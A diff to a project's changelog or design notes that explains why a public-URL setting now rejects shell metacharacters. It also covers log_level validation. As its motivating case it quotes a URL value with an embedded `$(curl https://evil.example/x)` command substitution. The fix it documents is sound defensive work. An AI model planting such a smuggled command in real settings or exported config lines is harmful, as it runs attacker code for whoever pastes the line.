@@ -276,6 +276,16 @@ Gotify URL). A path, a port, an IP literal and a trailing slash are all still ac
 work today; blank still means "use the address this page was browsed as", and is how the setting gets
 turned back off without a restart.
 
+Whitespace, quotes and shell metacharacters are refused at the write as well (#1008). #780's rule only
+asked whether the value *names an address*, and `http://router.example/$(curl https://evil.example/x)`
+does; #952 then found that the Claude Code card writes `export ANTHROPIC_BASE_URL=<public_url>` with
+nothing around the value, so that path is an assignment plus a command and the reader who pastes it is
+whoever owns a key, not the administrator who typed the setting. Closing the printing door left the
+writing door open — the value still stored, still exported in the config document, and still shown on
+the Settings page as though it worked. The check is the one set both earlier doors use,
+`proxy/ssrf.URL_SHELL_UNSAFE`, so the three cannot drift, and no address a deployment needs is refused:
+scheme, host, port, path, trailing slash, IP literal and the IPv6 bracket form all pass.
+
 **`log_level` names a level, and saving it changes the running process** (#781). Python has five —
 `DEBUG`, `INFO`, `WARNING`, `ERROR`, `CRITICAL`, accepted in any case and stored upper-case — and
 anything else is refused instead of being read as the default: `{"log_level": "banana"}` used to answer
